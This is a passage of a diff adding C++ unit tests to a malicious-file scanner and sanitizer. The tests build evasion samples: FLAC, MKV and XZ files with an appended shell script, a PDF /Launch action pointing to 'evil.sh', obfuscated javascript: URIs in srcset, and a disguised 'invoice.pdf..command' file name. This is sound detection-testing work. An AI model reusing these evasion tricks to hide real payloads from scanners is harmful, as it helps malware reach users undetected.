+    CHECK_EQ(r_tov.verdict, Verdict::RED);
+    CHECK(finding_codes(r_tov).count("TAR_SLIP_PATH_TRAVERSAL") == 1);
+}
+
+void test_media_and_core_r8_flac_tail_mkv_unknown_seg_double_dot_ext_and_vt_future_cache() {
+    TempEnv env;
+
+    // 1. FLAC with appended shell script -> RED FLAC_TRAILING_EXEC
+    ByteVec flac = {'f', 'L', 'a', 'C',
+                    0x80, 0x00, 0x00, 0x04, 0x00, 0x00, 0x00, 0x00, // last STREAMINFO block (4B)
+                    0xFF, 0xF8, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00};
+    ByteVec sh = ascii_to_bytes("#!/bin/sh\nid\n");
+    flac.insert(flac.end(), sh.begin(), sh.end());
+    auto r_flac = scan_file(env.write_file("tail.flac", flac));
+    CHECK_EQ(r_flac.verdict, Verdict::RED);
+    CHECK(finding_codes(r_flac).count("FLAC_TRAILING_EXEC") == 1);
+
+    // 2. MKV with unknown-size Segment (0x01FFFFFFFFFFFFFF) + trailing shell script -> RED MKV_TRAILING_EXEC
+    ByteVec mkv = {
+        0x1A, 0x45, 0xDF, 0xA3, 0x8C, // EBML header (12 bytes)
+        0x42, 0x82, 0x88, 'm', 'a', 't', 'r', 'o', 's', 'k', 'a', 0x00,
+        0x18, 0x53, 0x80, 0x67, 0x01, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, // Segment unknown size
+        0xEC, 0x82, 0x00, 0x00, // Void child (2 bytes)
+        0x00 // invalid EBML VINT 0x00 stops child walker before trailing exec
+    };
+    mkv.insert(mkv.end(), sh.begin(), sh.end());
+    auto r_mkv = scan_file(env.write_file("unknown_seg.mkv", mkv));
+    CHECK_EQ(r_mkv.verdict, Verdict::RED);
+    CHECK(finding_codes(r_mkv).count("MKV_TRAILING_EXEC") == 1);
+
+    // 3. Double-dot double-extension disguise ("invoice.pdf..command") -> RED FILENAME_DOUBLE_EXT_EXEC
+    auto r_dd = scan_file(env.write_str("invoice.pdf..command", "echo hi\n"));
+    CHECK_EQ(r_dd.verdict, Verdict::RED);
+    CHECK(finding_codes(r_dd).count("FILENAME_DOUBLE_EXT_EXEC") == 1);
+
+    // 4. vt_cache_get rejects poisoned far-future cached_at timestamps
+    std::string h = sha256_hex_bytes(sh.data(), sh.size());
+    vt_cache_put(h, 200, JsonValue::object(), /*now=*/1000000.0);
+    auto future_hit = vt_cache_get(h, 3600.0, /*now=*/1000.0);
+    CHECK(!future_hit.has_value());
+}
+
+void test_r9_pdf_nondict_paren_xz_excess_zeros_and_srcset_tab_desc() {
+    TempEnv env;
+
+    // 1. Non-dict obj 1 with unclosed '(' and missing endobj, followed by obj 2 with /Launch and stray ')' before endobj -> RED
+    std::string pdf =
+        "%PDF-1.7\n"
+        "1 0 obj (unclosed\n"
+        "2 0 obj << /S /Launch /F (evil.sh) /Note ) >> endobj\n"
+        "%%EOF\n";
+    auto r_pdf = scan_file(env.write_str("nondict_unclosed.pdf", pdf));
+    CHECK_EQ(r_pdf.verdict, Verdict::RED);
+    CHECK(finding_codes(r_pdf).count("PDF_LAUNCH") == 1);
+
+    // 2. CDR strips literal-tab java\tscript: and malicious descriptors inside srcset -> GREEN
+    std::string html =
+        "<html><body>"
+        "<source srcset=\"java\tscript:alert(1) 1x, local.png (javascript:alert(1)), ok.png 2x\"/>"
+        "</body></html>";
+    std::string p_html = env.write_str("srcset_r9.html", html);
+    CHECK_EQ(scan_file(p_html).verdict, Verdict::RED);
+    auto s_html = sanitize_file(p_html);
+    CHECK(s_html.success);
+    CHECK(s_html.after_report.has_value());
+    CHECK_EQ(s_html.after_report->verdict, Verdict::GREEN);
+    std::string clean_html = bytes_to_string(read_file_bytes(*s_html.output_path));
+    CHECK(clean_html.find("javascript") == std::string::npos);
+    CHECK(clean_html.find("ok.png 2x") != std::string::npos);
+
+#ifdef WARDEN_HAS_LZMA
+    // 3. XZ archive padded with >1 MiB of zeros followed by shell script -> MUST NOT return GREEN (detects trailing exec!)
+    ByteVec clean_tar;
+    append_tar_entry(clean_tar, "a.txt", '0', ascii_to_bytes("hello"));
+    finish_tar(clean_tar);
+    ByteVec xz_out(clean_tar.size() + 4096);
+    size_t xz_pos = 0;
+    lzma_ret lrc = lzma_easy_buffer_encode(1, LZMA_CHECK_CRC64, nullptr,
+                                           clean_tar.data(), clean_tar.size(),
+                                           xz_out.data(), &xz_pos, xz_out.size());
+    CHECK_EQ(lrc, LZMA_OK);
+    xz_out.resize(xz_pos);
+    xz_out.insert(xz_out.end(), 1024 * 1024 + 4, 0);
+    ByteVec sh = ascii_to_bytes("#!/bin/sh\nid\n");
+    xz_out.insert(xz_out.end(), sh.begin(), sh.end());
+    auto r_xz = scan_file(env.write_file("excess_zeros.tar.xz", xz_out));
+    CHECK_EQ(r_xz.verdict, Verdict::RED);
+    CHECK(finding_codes(r_xz).count("TAR_TRAILING_EXEC") == 1);
+#endif
+}
+
 } // namespace
 
 int main() {
@@ -820,6 +2613,46 @@ int main() {
         {"test_determinism_identical_json", test_determinism_identical_json},
         {"test_cli_exit_codes", test_cli_exit_codes},
         {"test_rules_toml_rejects_unknown_field", test_rules_toml_rejects_unknown_field},
+        {"test_zip64_integer_overflow_does_not_crash", test_zip64_integer_overflow_does_not_crash},
+        {"test_tar_pax_underflow_and_corrupt_trailer_does_not_mask_danger", test_tar_pax_underflow_and_corrupt_trailer_does_not_mask_danger},
+        {"test_concatenated_gzip_tar_detected", test_concatenated_gzip_tar_detected},
+        {"test_single_compressed_gz_executable_detected", test_single_compressed_gz_executable_detected},
+        {"test_pdf_hardening_evasions_and_huge_objnum", test_pdf_hardening_evasions_and_huge_objnum},
+        {"test_png_and_jpeg_fake_eof_evasion_and_metadata_exec", test_png_and_jpeg_fake_eof_evasion_and_metadata_exec},
+        {"test_mp4_overflow_and_small_tail_exec", test_mp4_overflow_and_small_tail_exec},
+        {"test_symlink_loop_protection_in_collect_targets", test_symlink_loop_protection_in_collect_targets},
+        {"test_standalone_svg_and_nested_pdf_in_zip_and_schemas_domain", test_standalone_svg_and_nested_pdf_in_zip_and_schemas_domain},
+        {"test_epub_sanitizer_resists_regex_bypasses", test_epub_sanitizer_resists_regex_bypasses},
+        {"test_util_hardening_limits_and_portability", test_util_hardening_limits_and_portability},
+        {"test_pdf_slash_endobj_missing_endobj_and_ascii85", test_pdf_slash_endobj_missing_endobj_and_ascii85},
+        {"test_zip_nul_byte_duplicate_and_lfh_mismatch", test_zip_nul_byte_duplicate_and_lfh_mismatch},
+        {"test_tar_pax_global_and_gzip_32k_boundary", test_tar_pax_global_and_gzip_32k_boundary},
+        {"test_epub_sanitizer_deep_nesting_xml_stylesheet_and_entity_url", test_epub_sanitizer_deep_nesting_xml_stylesheet_and_entity_url},
+        {"test_root_symlink_app_bundle_and_invalid_timeout", test_root_symlink_app_bundle_and_invalid_timeout},
+        {"test_png_compressed_itxt_and_mkv_attachments_and_mp3_no_dup", test_png_compressed_itxt_and_mkv_attachments_and_mp3_no_dup},
+        {"test_pdf_comment_obj_evasion_chained_filters_and_octal_uri", test_pdf_comment_obj_evasion_chained_filters_and_octal_uri},
+        {"test_sanitizer_abrupt_comment_style_entities_and_plain_zip_svg", test_sanitizer_abrupt_comment_style_entities_and_plain_zip_svg},
+        {"test_detect_magic_utf8_boundary_bom_and_json_underflow", test_detect_magic_utf8_boundary_bom_and_json_underflow},
+        {"test_sanitizer_preserves_xhtml_backslashes_and_strips_image_metadata_and_svg", test_sanitizer_preserves_xhtml_backslashes_and_strips_image_metadata_and_svg},
+        {"test_pdf_objstm_chained_filters_and_indirect_uri", test_pdf_objstm_chained_filters_and_indirect_uri},
+        {"test_mp4_moov_udta_and_ogg_opustags_and_tar_metadata_bomb", test_mp4_moov_udta_and_ogg_opustags_and_tar_metadata_bomb},
+        {"test_sanitizer_style_tag_script_escape_and_png_custom_chunk_and_jpeg_adobe", test_sanitizer_style_tag_script_escape_and_png_custom_chunk_and_jpeg_adobe},
+        {"test_pdf_uncompressed_objstm_and_zip_fake_eocd_and_stored_mismatch", test_pdf_uncompressed_objstm_and_zip_fake_eocd_and_stored_mismatch},
+        {"test_markup_entity_and_utf16_svg_and_tar_trailing_exec", test_markup_entity_and_utf16_svg_and_tar_trailing_exec},
+        {"test_pdf_unmatched_paren_embedded_endstream_objstm_dup_and_indirect_filter", test_pdf_unmatched_paren_embedded_endstream_objstm_dup_and_indirect_filter},
+        {"test_zip_fake_empty_eocd_and_gzip_tar_trailing_exec_and_pax_global_meta", test_zip_fake_empty_eocd_and_gzip_tar_trailing_exec_and_pax_global_meta},
+        {"test_html5_doctype_differential_entities_css_space_srcset_and_utf16_cdr", test_html5_doctype_differential_entities_css_space_srcset_and_utf16_cdr},
+        {"test_jpeg_app0_mp4_uuid_mkv_tags_ogg_multipage_json_ub_and_equivalent_inplace", test_jpeg_app0_mp4_uuid_mkv_tags_ogg_multipage_json_ub_and_equivalent_inplace},
+        {"test_pdf_r7_objstm_overlap_oom_unclosed_parens_eof_in_obj_and_endstream_deadzone", test_pdf_r7_objstm_overlap_oom_unclosed_parens_eof_in_obj_and_endstream_deadzone},
+        {"test_tar_r7_xz_trailing_exec_conttype_pax_clear_and_nested_gz_exec", test_tar_r7_xz_trailing_exec_conttype_pax_clear_and_nested_gz_exec},
+        {"test_zip_r7_fake_eocd_in_comment_dir_nul_symlink_nul_and_nested_tail", test_zip_r7_fake_eocd_in_comment_dir_nul_symlink_nul_and_nested_tail},
+        {"test_markup_r7_bogus_pi_cdata_nested_lt_stray_quote_css_entities_and_public_dtd", test_markup_r7_bogus_pi_cdata_nested_lt_stray_quote_css_entities_and_public_dtd},
+        {"test_magic_r7_utf16_nonascii_gif_html_polyglot_app_slash_and_media_gaps", test_magic_r7_utf16_nonascii_gif_html_polyglot_app_slash_and_media_gaps},
+        {"test_pdf_r8_cross_obj_unclosed_paren_openaction_spoof_comment_obf_and_hex_uri", test_pdf_r8_cross_obj_unclosed_paren_openaction_spoof_comment_obf_and_hex_uri},
+        {"test_markup_r8_tab_uri_closing_tag_attrs_srcset_data_comma_and_long_xml_comment", test_markup_r8_tab_uri_closing_tag_attrs_srcset_data_comma_and_long_xml_comment},
+        {"test_zip_tar_r8_crc_mismatch_still_scans_double_gz_fake_concat_and_ustar_override", test_zip_tar_r8_crc_mismatch_still_scans_double_gz_fake_concat_and_ustar_override},
+        {"test_media_and_core_r8_flac_tail_mkv_unknown_seg_double_dot_ext_and_vt_future_cache", test_media_and_core_r8_flac_tail_mkv_unknown_seg_double_dot_ext_and_vt_future_cache},
+        {"test_r9_pdf_nondict_paren_xz_excess_zeros_and_srcset_tab_desc", test_r9_pdf_nondict_paren_xz_excess_zeros_and_srcset_tab_desc},
     };
 
     int passed = 0;
